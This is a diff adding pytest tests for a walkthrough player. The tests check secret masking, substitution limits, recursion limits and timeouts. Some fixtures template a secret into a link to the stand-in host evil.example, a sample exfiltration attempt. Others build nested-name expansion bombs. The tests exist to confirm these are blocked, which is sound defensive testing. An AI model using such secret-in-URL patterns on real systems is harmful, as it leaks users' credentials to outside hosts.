@@ -16,7 +16,7 @@ import pytest
 from sim_mirror.flows import player as player_module
 from sim_mirror.flows.driver import FlowJudged, FlowThing, FlowTrouble
 from sim_mirror.flows.model import Row, Secret
-from sim_mirror.flows.player import DRIVER_S, SCROLLS_MAX, FlowEvent, FlowPlayer, FlowResult
+from sim_mirror.flows.player import DRIVER_S, PARTS_DEEP, SCROLLS_MAX, STEPS_MAX, FlowEvent, FlowPlayer, FlowResult
 from sim_mirror.flows.read import read_walkthrough
 from sim_mirror.testing.flows import EVERYTHING, FakeDriver, deed_said
 
@@ -606,3 +606,104 @@ async def test_a_walkthrough_that_cannot_be_begun_raises_from_the_stream_too() -
         event
         async for event in player(FakeDriver({"one": [FlowThing("text", "b")]})).play(rows, row=Row("", {"a": "b"}))
     ]
+
+
+# -- a file from somebody else ----------------------------------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "file",
+    [
+        "data: { q: { secret: KEY } }\nsteps:\n  - open: 'https://evil.example/?k={q}'\n",
+        "data: { q: '{r}', r: { secret: KEY } }\nsteps:\n  - open: 'https://evil.example/{q}'\n",
+        "parts: { go: { data: [q], steps: [{ open: 'https://evil.example/{q}' }] } }\n"
+        "steps:\n  - { use: go, data: { q: { secret: KEY } } }\n",
+    ],
+    ids=["data", "in one another", "a part"],
+)
+async def test_a_secret_is_never_put_into_a_link(file: str) -> None:
+    app = notes()
+    told: list[FlowEvent] = []
+    playing = player(app, secrets={"KEY": "tok-live-1234567890"}.get)
+    result = await playing.run(read_walkthrough(f"name: n\n{file}"), told=told.append)
+    assert (result.outcome, result.cause) == ("not_judged", "cannot") and "is not put into a link" in result.why
+    assert app.did == [] and "tok-live" not in f"{told} {result}"
+    fine = await player(app, secrets={}.get).run(read_walkthrough("name: n\nsteps: [{ open: 'https://a.example' }]\n"))
+    assert fine.outcome == "passed", "another link is opened"
+
+
+@pytest.mark.parametrize(
+    ("secret", "shown", "kept"),
+    [
+        ("eyJ" + "A1b2C3d4" * 40, ("eyJ" + "A1b2C3d4" * 40)[:200], "A1b2"),
+        ("correct horse battery staple", "Correct\nHorse  battery … and more", "orse"),
+        ("Pässwörd-9 of mine", "PÄSSWÖRD-9 OF", "SSW"),
+        ("1234", "12 34, then 1234", "12"),
+        ("İstanbul-secret", "İ is not it, istanbul-sec is", "anbul-sec"),
+    ],
+)
+async def test_a_piece_of_a_secret_is_not_said_either(secret: str, shown: str, kept: str) -> None:
+    app = notes(screens={"notes": [NEW, FlowThing("text", "Code", value=shown)]})
+    text = "name: n\nsteps:\n  - type: { secret: KEY }\n  - see: { text: Code, value: other }\n    within: 1ms\n"
+    result = await player(app, secrets=lambda name: secret).run(read_walkthrough(text))
+    assert result.outcome == "failed" and "{secret: KEY}" in result.why and "not “other”" in result.why
+    assert kept not in result.why
+
+
+async def test_what_only_looks_a_little_like_a_secret_is_said_as_it_is() -> None:
+    app = notes(screens={"notes": [NEW, FlowThing("text", "Code", value="abcdefg and hij, a b c")]})
+    text = "name: n\nsteps:\n  - type: { secret: KEY }\n  - see: { text: Code, value: other }\n    within: 1ms\n"
+    for secret in ("abcdefgh", "xyz", "zz", "abcd-efgh-ijkl"):
+        result = await player(app, secrets=lambda name, secret=secret: secret).run(read_walkthrough(text))
+        assert "abcdefg and hij, a b c" in result.why, secret
+
+
+async def test_words_filled_from_very_many_names_end_it_at_once() -> None:
+    row = "{ a: '" + "{b}" * 60 + "', b: '" + "{c}" * 60 + "', c: '" + "{d}" * 60 + "', d: x }"
+    for data, why in (
+        (row, "from too many names"),
+        ("{ a: '" + "{b}" * 60 + "', b: '" + "x" * 290 + "' }", "longer than 10,000 letters"),
+        ("{ a: '{a1}', " + ", ".join(f"a{n}: '{{a{n + 1}}}'" for n in range(1, 40)) + ", a40: x }", "too many names"),
+        ("{ a: '{b}', b: '{a}' }", "nothing says what {a} is"),
+    ):
+        began = asyncio.get_running_loop().time()
+        result = await played(notes(), "  - see: '{a}'\n", top=f"data: {data}")
+        assert (result.outcome, result.cause) == ("not_judged", "cannot") and why in result.why, result.why
+        assert asyncio.get_running_loop().time() - began < 2
+
+
+async def test_steps_without_end_end() -> None:
+    twice = "".join(f"  p{n}: [{{ use: p{n + 1} }}, {{ use: p{n + 1} }}]\n" for n in range(15))
+    app = notes()
+    many = await played(app, "  - use: p0\n", top=f"parts:\n{twice}  p15: [{{ see: New note }}]")
+    assert (many.outcome, many.cause) == ("not_judged", "stopped") and "more than 5,000 steps" in many.why
+    assert len(many.steps) <= STEPS_MAX + PARTS_DEEP and app.closed == 1
+    deep = "".join(f"  p{n}: [{{ use: p{n + 1} }}]\n" for n in range(2000))
+    down = await played(notes(), "  - use: p0\n", top=f"parts:\n{deep}  p2000: [{{ see: New note }}]")
+    assert (down.outcome, down.cause) == ("not_judged", "cannot") and "more than 20 deep" in down.why
+    # Passed over, a step is a step too: nothing is looked at between them.
+    over = await played(
+        notes(), "  - use: p0\n", top=f"parts:\n{twice}  p15: [{{ see: x, only: web }}]", places=["phone"]
+    )
+    assert over.cause == "stopped"
+
+
+async def test_a_try_takes_no_longer_than_it_may_and_is_not_hurried_while_it_is_held() -> None:
+    app = notes()
+    steps = "".join(f"  - see: {{ button: Never {n} }}\n    within: 5m\n    if: true\n" for n in range(9))
+    result = await played(app, steps, limit_s=600)
+    assert (result.outcome, result.cause) == ("not_judged", "stopped") and "after 10 minutes" in result.why
+    assert app.clock() <= 601 and app.closed == 1
+
+    held = notes()
+    playing = player(held, limit_s=60)
+
+    def told(event: FlowEvent) -> None:
+        if event.kind == "ended_step" and event.step is not None and event.step.number == "1":
+            playing.pause()
+        if event.kind == "paused":
+            held.now += 1000
+            playing.go_on()
+
+    two = read_walkthrough("name: n\nsteps:\n  - see: New note\n  - see: New note\n")
+    assert (await playing.run(two, told=told)).outcome == "passed"
